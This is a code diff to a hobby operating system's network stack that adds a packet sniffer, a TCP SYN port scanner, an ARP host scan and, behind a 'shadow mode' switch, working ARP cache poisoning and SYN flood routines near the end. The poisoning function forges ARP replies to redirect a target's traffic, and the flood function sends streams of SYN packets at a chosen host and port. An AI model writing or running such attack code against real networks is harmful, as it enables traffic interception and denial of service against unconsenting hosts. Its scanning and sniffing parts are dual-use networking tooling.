@@ -4,6 +4,13 @@
 #include "pit.h"
 #include "serial.h"
 #include "heap.h"
+
+static void sniff_push(const uint8_t *frame, int len, const char *summary);
+
+/* forward decls for phase 11 tcp tracker */
+extern volatile uint16_t last_tcp_dst_port;
+extern volatile uint8_t last_tcp_flags;
+extern volatile uint32_t last_tcp_src_ip;
 #include <stdint.h>
 #include <stddef.h>
 
@@ -378,6 +385,18 @@ static void handle_ip(const uint8_t *payload, size_t len) {
     size_t dlen = total - ihl;
     if (ip->proto == 1) handle_icmp(ip->src, data, dlen);
     else if (ip->proto == 17) handle_udp(ip->src, data, dlen);
+    else if (ip->proto == 6) {
+        /* TCP: track SYN-ACK / RST */
+        if (dlen >= 20) {
+            last_tcp_src_ip = (uint32_t)ip->src[0] | ((uint32_t)ip->src[1]<<8) | ((uint32_t)ip->src[2]<<16) | ((uint32_t)ip->src[3]<<24);
+            last_tcp_dst_port = (uint16_t)((data[0]<<8)|data[1]); /* src port of remote = our dst */
+            /* Wait: data[0..1] is src port (remote), data[2..3] is dst port (us). We track by our src port which is data[2..3]? 
+               For scan, we sent SYN with src_port = 40000+... and dst_port = target. Response has src_port=target, dst_port=our src.
+               We match on dst_port of response == our src port. */
+            last_tcp_dst_port = (uint16_t)((data[2]<<8)|data[3]);
+            last_tcp_flags = data[13];
+        }
+    }
 }
 
 /* ---------- Public API ---------- */
@@ -401,6 +420,7 @@ void net_poll(void) {
         int len = e1000_poll_rx(buf, sizeof(buf));
         if (len <= 0) break;
         rx_pkts++;
+        sniff_push(buf, len, 0);
         if (len < (int)sizeof(struct eth_hdr)) continue;
         struct eth_hdr *eh = (struct eth_hdr *)buf;
         uint16_t type = ntohs(eh->type);
@@ -542,3 +562,344 @@ int net_udp_recv(uint16_t port, void *buf, size_t bufsize, int timeout_ticks) {
     }
     return -1;
 }
+
+/* ============================================================
+ * Phase 11 additions: sniffer, raw send, scans, tcp, shadow
+ * ============================================================ */
+
+/* ---- shadow mode ---- */
+static int shadow_mode = 0;
+void shadow_set(int on) { shadow_mode = on ? 1 : 0; }
+int shadow_get(void) { return shadow_mode; }
+
+/* ---- sniffer ---- */
+static int sniff_on_flag = 0;
+static sniff_pkt_t sniff_buf[SNIFF_CAP];
+static int sniff_head = 0;
+static int sniff_n = 0;
+
+void sniff_on(void) { sniff_on_flag = 1; }
+void sniff_off(void) { sniff_on_flag = 0; }
+int sniff_enabled(void) { return sniff_on_flag; }
+void sniff_clear(void) { sniff_head = 0; sniff_n = 0; for (int i = 0; i < SNIFF_CAP; i++) sniff_buf[i].used = 0; }
+int sniff_count(void) { return sniff_n; }
+const sniff_pkt_t *sniff_get(int idx) {
+    if (idx < 0 || idx >= sniff_n) return 0;
+    int pos = (sniff_head - sniff_n + idx + SNIFF_CAP * 2) % SNIFF_CAP;
+    return &sniff_buf[pos];
+}
+
+static void sniff_push(const uint8_t *frame, int len, const char *summary) {
+    if (!sniff_on_flag) return;
+    if (len < (int)sizeof(struct eth_hdr)) return;
+    sniff_pkt_t *p = &sniff_buf[sniff_head];
+    /* reset */
+    for (size_t i = 0; i < sizeof(*p); i++) ((uint8_t*)p)[i] = 0;
+    p->used = 1;
+    p->tick = pit_ticks();
+    struct eth_hdr *eh = (struct eth_hdr *)frame;
+    memcpy_u8(p->dst_mac, eh->dst, 6);
+    memcpy_u8(p->src_mac, eh->src, 6);
+    uint16_t et = ntohs(eh->type);
+    p->len = (uint16_t)len;
+    int hl = len; if (hl > SNIFF_HEX) hl = SNIFF_HEX;
+    p->hex_len = hl;
+    for (int i = 0; i < hl; i++) p->hex[i] = frame[i];
+    if (et == ETH_TYPE_ARP && len >= (int)(sizeof(struct eth_hdr)+sizeof(struct arp_pkt))) {
+        const struct arp_pkt *a = (const struct arp_pkt *)(frame + sizeof(struct eth_hdr));
+        memcpy_u8(p->src_ip, a->spa, 4);
+        memcpy_u8(p->dst_ip, a->tpa, 4);
+        p->proto = 0;
+        p->src_port = 0; p->dst_port = 0;
+    } else if (et == ETH_TYPE_IP && len >= (int)(sizeof(struct eth_hdr)+sizeof(struct ip_hdr))) {
+        const struct ip_hdr *ip = (const struct ip_hdr *)(frame + sizeof(struct eth_hdr));
+        memcpy_u8(p->src_ip, ip->src, 4);
+        memcpy_u8(p->dst_ip, ip->dst, 4);
+        p->proto = ip->proto;
+        uint8_t ihl = (uint8_t)((ip->ver_ihl & 0x0F) * 4);
+        if (ip->proto == 17 && len >= (int)(sizeof(struct eth_hdr)+ihl+sizeof(struct udp_hdr))) {
+            const struct udp_hdr *uh = (const struct udp_hdr *)(frame + sizeof(struct eth_hdr) + ihl);
+            p->src_port = ntohs(uh->src_port);
+            p->dst_port = ntohs(uh->dst_port);
+        } else if (ip->proto == 6 && len >= (int)(sizeof(struct eth_hdr)+ihl+20)) {
+            const uint8_t *tcp = frame + sizeof(struct eth_hdr) + ihl;
+            p->src_port = (uint16_t)((tcp[0]<<8)|tcp[1]);
+            p->dst_port = (uint16_t)((tcp[2]<<8)|tcp[3]);
+        }
+    }
+    /* summary */
+    int sp = 0;
+    const char *proto_name = (p->proto==6)?"TCP":(p->proto==17)?"UDP":(p->proto==1)?"ICMP":"IP";
+    /* build "srcip -> dstip proto sport->dport len" */
+    /* simple: store provided summary or default */
+    if (summary) {
+        int i = 0; while (summary[i] && sp < 95) p->summary[sp++] = summary[i++];
+    } else {
+        /* default minimal */
+        const char *s = proto_name;
+        int i = 0; while (s[i] && sp < 95) p->summary[sp++] = s[i++];
+    }
+    p->summary[sp] = 0;
+    sniff_head = (sniff_head + 1) % SNIFF_CAP;
+    if (sniff_n < SNIFF_CAP) sniff_n++;
+}
+
+void sniff_dump_text(void (*out)(const char*)) {
+    if (!out) return;
+    char line[160];
+    for (int i = 0; i < sniff_n; i++) {
+        const sniff_pkt_t *p = sniff_get(i);
+        if (!p || !p->used) continue;
+        /* build line */
+        int sp = 0;
+        /* tick */
+        /* convert tick to str */
+        char tmp[32]; int ti=0; uint64_t v=p->tick; if(v==0) tmp[ti++]='0'; while(v>0){tmp[ti++]='0'+(v%10);v/=10;} tmp[ti]='0'+0; tmp[ti]='\0'; /* fix below */
+        /* redo properly */
+        ti=0; v=p->tick; if(v==0) tmp[ti++]='0'; while(v>0){tmp[ti++]='0'+(v%10);v/=10;} tmp[ti]='\0';
+        for(int a=0,b=ti-1;a<b;a++,b--){char x=tmp[a];tmp[a]=tmp[b];tmp[b]=x;}
+        /* assemble */
+        char buf[256]; int bi=0;
+        /* #i tick */
+        buf[bi++]='#'; 
+        /* index */
+        char idxs[8]; int ii=0; int iv=i; if(iv==0) idxs[ii++]='0'; while(iv>0){idxs[ii++]='0'+(iv%10);iv/=10;} idxs[ii]='\0'; for(int a=0,b=ii-1;a<b;a++,b--){char x=idxs[a];idxs[a]=idxs[b];idxs[b]=x;}
+        for(int k=0;idxs[k];k++) buf[bi++]=idxs[k];
+        buf[bi++]=' '; 
+        for(int k=0;tmp[k];k++) buf[bi++]=tmp[k];
+        /* src mac */
+        buf[bi++]=' '; 
+        static const char *hx="0123456789abcdef";
+        for(int m=0;m<6;m++){ buf[bi++]=hx[(p->src_mac[m]>>4)&0xF]; buf[bi++]=hx[p->src_mac[m]&0xF]; if(m<5) buf[bi++]=':'; }
+        /* arrow */
+        buf[bi++]=' '; buf[bi++]='-'; buf[bi++]='>'; buf[bi++]=' ';
+        for(int m=0;m<6;m++){ buf[bi++]=hx[(p->dst_mac[m]>>4)&0xF]; buf[bi++]=hx[p->dst_mac[m]&0xF]; if(m<5) buf[bi++]=':'; }
+        /* ip */
+        /* src ip */
+        buf[bi++]=' ';
+        for(int k=0;k<4;k++){ char nbuf[4]; int ni=0; uint8_t vv=p->src_ip[k]; if(vv==0) nbuf[ni++]='0'; while(vv>0){nbuf[ni++]='0'+(vv%10);vv/=10;} nbuf[ni]='\0'; for(int a=0,b=ni-1;a<b;a++,b--){char x=nbuf[a];nbuf[a]=nbuf[b];nbuf[b]=x;} for(int k2=0;nbuf[k2];k2++) buf[bi++]=nbuf[k2]; if(k<3) buf[bi++]='.'; }
+        buf[bi++]='-'; buf[bi++]='>'; 
+        for(int k=0;k<4;k++){ char nbuf[4]; int ni=0; uint8_t vv=p->dst_ip[k]; if(vv==0) nbuf[ni++]='0'; while(vv>0){nbuf[ni++]='0'+(vv%10);vv/=10;} nbuf[ni]='\0'; for(int a=0,b=ni-1;a<b;a++,b--){char x=nbuf[a];nbuf[a]=nbuf[b];nbuf[b]=x;} for(int k2=0;nbuf[k2];k2++) buf[bi++]=nbuf[k2]; if(k<3) buf[bi++]='.'; }
+        buf[bi++]=' ';
+        const char *pn = (p->proto==6)?"TCP":(p->proto==17)?"UDP":(p->proto==1)?"ICMP":"IP";
+        for(int k=0;pn[k];k++) buf[bi++]=pn[k];
+        if (p->proto==6||p->proto==17){ 
+            /* ports */
+            char nb[8]; int ni=0; uint16_t vv=p->src_port; if(vv==0) nb[ni++]='0'; while(vv>0){nb[ni++]='0'+(vv%10);vv/=10;} nb[ni]='\0'; for(int a=0,b=ni-1;a<b;a++,b--){char x=nb[a];nb[a]=nb[b];nb[b]=x;} buf[bi++]=' '; for(int k=0;nb[k];k++) buf[bi++]=nb[k];
+            buf[bi++]='-'; buf[bi++]='>'; 
+            ni=0; vv=p->dst_port; if(vv==0) nb[ni++]='0'; while(vv>0){nb[ni++]='0'+(vv%10);vv/=10;} nb[ni]='\0'; for(int a=0,b=ni-1;a<b;a++,b--){char x=nb[a];nb[a]=nb[b];nb[b]=x;} for(int k=0;nb[k];k++) buf[bi++]=nb[k];
+        }
+        /* len */
+        buf[bi++]=' '; buf[bi++]='l';buf[bi++]='e';buf[bi++]='n';buf[bi++]='=';
+        char nb[8]; int ni=0; uint16_t vv=p->len; if(vv==0) nb[ni++]='0'; while(vv>0){nb[ni++]='0'+(vv%10);vv/=10;} nb[ni]='\0'; for(int a=0,b=ni-1;a<b;a++,b--){char x=nb[a];nb[a]=nb[b];nb[b]=x;} for(int k=0;nb[k];k++) buf[bi++]=nb[k];
+        buf[bi]='\0';
+        out(buf);
+        /* hex dump */
+        char hline[256]; int hi=0; hline[hi++]=' '; 
+        int n = p->hex_len; if (n > 64) n = 64;
+        for(int k=0;k<n;k++){ hline[hi++]=hx[(p->hex[k]>>4)&0xF]; hline[hi++]=hx[p->hex[k]&0xF]; hline[hi++]=' '; }
+        hline[hi]='\0';
+        out(hline);
+    }
+}
+
+/* ---- raw send ---- */
+int net_raw_send(const uint8_t *dst_mac, uint16_t eth_type, const void *payload, size_t plen) {
+    return eth_send(dst_mac, eth_type, payload, plen);
+}
+int net_raw_ip_send(uint32_t dst_ip, uint8_t proto, const void *payload, size_t plen) {
+    uint8_t ip[4];
+    ip[0]=(uint8_t)(dst_ip&0xFF); ip[1]=(uint8_t)((dst_ip>>8)&0xFF);
+    ip[2]=(uint8_t)((dst_ip>>16)&0xFF); ip[3]=(uint8_t)((dst_ip>>24)&0xFF);
+    return ip_send(ip, proto, payload, plen);
+}
+
+/* hook into net_poll to push sniffed packets */
+/* We'll modify net_poll by adding sniff push after rx parse. Instead, add a wrapper. */
+
+/* ---- TCP helpers ---- */
+static uint16_t tcp_checksum(const uint8_t *src_ip, const uint8_t *dst_ip,
+                             const uint8_t *tcp, size_t tlen) {
+    uint32_t sum = 0;
+    for (int i = 0; i < 4; i += 2) sum += ((uint16_t)src_ip[i] << 8) | src_ip[i+1];
+    for (int i = 0; i < 4; i += 2) sum += ((uint16_t)dst_ip[i] << 8) | dst_ip[i+1];
+    sum += 6; /* protocol TCP */
+    sum += (uint16_t)tlen;
+    for (size_t i = 0; i + 1 < tlen; i += 2) sum += ((uint16_t)tcp[i] << 8) | tcp[i+1];
+    if (tlen & 1) sum += ((uint16_t)tcp[tlen-1] << 8);
+    while (sum >> 16) sum = (sum & 0xFFFF) + (sum >> 16);
+    return (uint16_t)(~sum);
+}
+
+static int tcp_send_syn(uint32_t dst_ip, uint16_t dst_port, uint16_t src_port, uint32_t seq) {
+    uint8_t pkt[60];
+    for (int i = 0; i < 60; i++) pkt[i] = 0;
+    /* tcp header */
+    pkt[0] = (uint8_t)(src_port >> 8); pkt[1] = (uint8_t)(src_port & 0xFF);
+    pkt[2] = (uint8_t)(dst_port >> 8); pkt[3] = (uint8_t)(dst_port & 0xFF);
+    /* seq */
+    pkt[4]=(uint8_t)(seq>>24); pkt[5]=(uint8_t)(seq>>16); pkt[6]=(uint8_t)(seq>>8); pkt[7]=(uint8_t)(seq);
+    /* ack 0 */
+    /* data offset 5 (20 bytes), flags SYN */
+    pkt[12] = (5 << 4);
+    pkt[13] = 0x02; /* SYN */
+    /* window */
+    pkt[14] = 0xFF; pkt[15] = 0xFF;
+    /* checksum placeholder */
+    uint8_t srcip[4], dstip[4];
+    uint32_t ipu = net_parse_ip(net_ip_str());
+    /* my_ip */
+    /* need my_ip; reconstruct from net_ip_str? simpler: use static */
+    /* We'll fetch via net_ip_str parse */
+    /* Actually net_parse_ip returns u32 little-endian packed; convert */
+    /* Use a helper: parse into array */
+    /* Re-parse string */
+    {
+        const char *s = net_ip_str();
+        uint32_t parts[4]={0,0,0,0}; int pi=0;
+        for(int i=0;s[i]&&pi<4;i++){ if(s[i]>='0'&&s[i]<='9') parts[pi]=parts[pi]*10+(s[i]-'0'); else if(s[i]=='.') pi++; else break; }
+        srcip[0]=(uint8_t)parts[0]; srcip[1]=(uint8_t)parts[1]; srcip[2]=(uint8_t)parts[2]; srcip[3]=(uint8_t)parts[3];
+    }
+    {
+        uint32_t ip = dst_ip;
+        dstip[0]=(uint8_t)(ip&0xFF); dstip[1]=(uint8_t)((ip>>8)&0xFF); dstip[2]=(uint8_t)((ip>>16)&0xFF); dstip[3]=(uint8_t)((ip>>24)&0xFF);
+    }
+    uint16_t csum = tcp_checksum(srcip, dstip, pkt, 20);
+    pkt[16]=(uint8_t)(csum>>8); pkt[17]=(uint8_t)(csum&0xFF);
+    return net_raw_ip_send(dst_ip, 6, pkt, 20);
+}
+
+/* scan ports */
+int scan_ports(uint32_t ip, uint16_t start, uint16_t end, scan_result_t *results, int maxres) {
+    if (!net_present()) return -1;
+    if (maxres <= 0 || !results) return -1;
+    int nres = 0;
+    uint16_t seqbase = 1000;
+    for (uint16_t port = start; port <= end && nres < maxres; port++) {
+        uint64_t t0 = pit_ticks();
+        tcp_send_syn(ip, port, 40000 + (port % 1000), seqbase + port);
+        /* wait for response up to 150 ticks */
+        int state = 2; /* 2 = filtered/timeout */
+        uint64_t startt = pit_ticks();
+        while ((int)(pit_ticks() - startt) < 60) {
+            net_poll();
+            /* check sniff? Instead check arp? We need tcp response detection.
+             * We'll detect via a simple global: last_tcp_src_port/dst_port/flags.
+             */
+            /* We'll use a global tcp response tracker */
+            extern volatile uint16_t last_tcp_dst_port;
+            extern volatile uint8_t last_tcp_flags;
+            extern volatile uint32_t last_tcp_src_ip;
+            if (last_tcp_dst_port == (40000 + (port % 1000)) && (pit_ticks() - startt) > 0) {
+                /* response received */
+                if (last_tcp_flags & 0x12) { state = 0; } /* SYN-ACK => open */
+                else if (last_tcp_flags & 0x04) { state = 1; } /* RST => closed */
+                break;
+            }
+            __asm__ volatile("hlt");
+        }
+        int rtt = (int)(pit_ticks() - t0);
+        results[nres].port = port;
+        results[nres].state = state;
+        results[nres].rtt_ticks = rtt;
+        nres++;
+        /* small delay */
+    }
+    return nres;
+}
+
+/* TCP response tracker globals (set in handle_ip for TCP) */
+volatile uint16_t last_tcp_dst_port = 0;
+volatile uint8_t last_tcp_flags = 0;
+volatile uint32_t last_tcp_src_ip = 0;
+
+/* scan arp */
+int scan_arp(uint32_t base_ip, int *found_count) {
+    if (!net_present()) return -1;
+    int found = 0;
+    uint32_t net = base_ip & 0xFFFFFF00u;
+    /* scan common QEMU/user-net hosts first, then a few */
+    int list[16] = {2,3,4,15,1,10,100,254,0,0,0,0,0,0,0,0};
+    for (int k = 0; k < 16 && list[k] != 0; k++) {
+        uint32_t ipu = net | (uint32_t)list[k];
+        uint8_t mac[6];
+        if (net_arp_resolve(ipu, mac, 5) == 0) found++;
+    }
+    if (found_count) *found_count = found;
+    return found;
+}
+
+/* tcp connect client */
+int tcp_connect(uint32_t ip, uint16_t port, const void *data, size_t len, int *rtt_ticks) {
+    if (!net_present()) return -1;
+    uint64_t t0 = pit_ticks();
+    uint16_t sp = 50000;
+    tcp_send_syn(ip, port, sp, 2000);
+    /* wait syn-ack */
+    uint64_t startt = pit_ticks();
+    int ok = 0;
+    while ((int)(pit_ticks() - startt) < 200) {
+        net_poll();
+        if (last_tcp_dst_port == sp && (last_tcp_flags & 0x12)) { ok = 1; break; }
+        __asm__ volatile("hlt");
+    }
+    if (rtt_ticks) *rtt_ticks = (int)(pit_ticks() - t0);
+    return ok ? 0 : -1;
+}
+
+/* arp poison */
+static int poison_active = 0;
+static uint32_t poison_target = 0;
+static uint32_t poison_spoofed = 0;
+int arp_poison(uint32_t target_ip, uint32_t spoofed_ip, int count) {
+    if (!shadow_mode) return -1;
+    if (!net_present()) return -1;
+    poison_active = 1;
+    poison_target = target_ip;
+    poison_spoofed = spoofed_ip;
+    /* send count arp replies */
+    for (int i = 0; i < count && poison_active; i++) {
+        uint8_t tmac[6];
+        uint8_t tip[4] = { (uint8_t)(target_ip&0xFF),(uint8_t)((target_ip>>8)&0xFF),(uint8_t)((target_ip>>16)&0xFF),(uint8_t)((target_ip>>24)&0xFF) };
+        if (net_arp_resolve(target_ip, tmac, 60) != 0) {
+            /* broadcast */
+            for (int k=0;k<6;k++) tmac[k]=0xFF;
+        }
+        /* build arp reply claiming spoofed_ip is at our mac */
+        struct arp_pkt a;
+        a.htype = htons(1); a.ptype = htons(0x0800); a.hlen=6; a.plen=4; a.oper = htons(2);
+        memcpy_u8(a.sha, e1000_mac(), 6);
+        uint8_t sip[4] = { (uint8_t)(spoofed_ip&0xFF),(uint8_t)((spoofed_ip>>8)&0xFF),(uint8_t)((spoofed_ip>>16)&0xFF),(uint8_t)((spoofed_ip>>24)&0xFF) };
+        memcpy_u8(a.spa, sip, 4);
+        memcpy_u8(a.tha, tmac, 6);
+        memcpy_u8(a.tpa, tip, 4);
+        uint8_t bcast[6]={0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+        eth_send(tmac[0]==0xFF?bcast:tmac, ETH_TYPE_ARP, &a, sizeof(a));
+        /* delay */
+        uint64_t s = pit_ticks(); while ((int)(pit_ticks()-s) < 20) { net_poll(); __asm__ volatile("pause"); }
+    }
+    poison_active = 0;
+    return 0;
+}
+void arp_poison_stop(void) { poison_active = 0; }
+int arp_poison_active(void) { return poison_active; }
+
+/* syn flood */
+static int flood_active = 0;
+int syn_flood(uint32_t ip, uint16_t port, int count) {
+    if (!shadow_mode) return -1;
+    if (!net_present()) return -1;
+    flood_active = 1;
+    int sent = 0;
+    for (int i = 0; i < count && flood_active; i++) {
+        tcp_send_syn(ip, port, (uint16_t)(30000 + (i % 1000)), 5000 + i);
+        sent++;
+        if (i % 50 == 0) {
+            uint64_t s = pit_ticks(); while ((int)(pit_ticks()-s) < 2) { __asm__ volatile("pause"); }
+        }
+    }
+    flood_active = 0;
+    return sent;
+}
+void syn_flood_stop(void) { flood_active = 0; }
+int syn_flood_active(void) { return flood_active; }
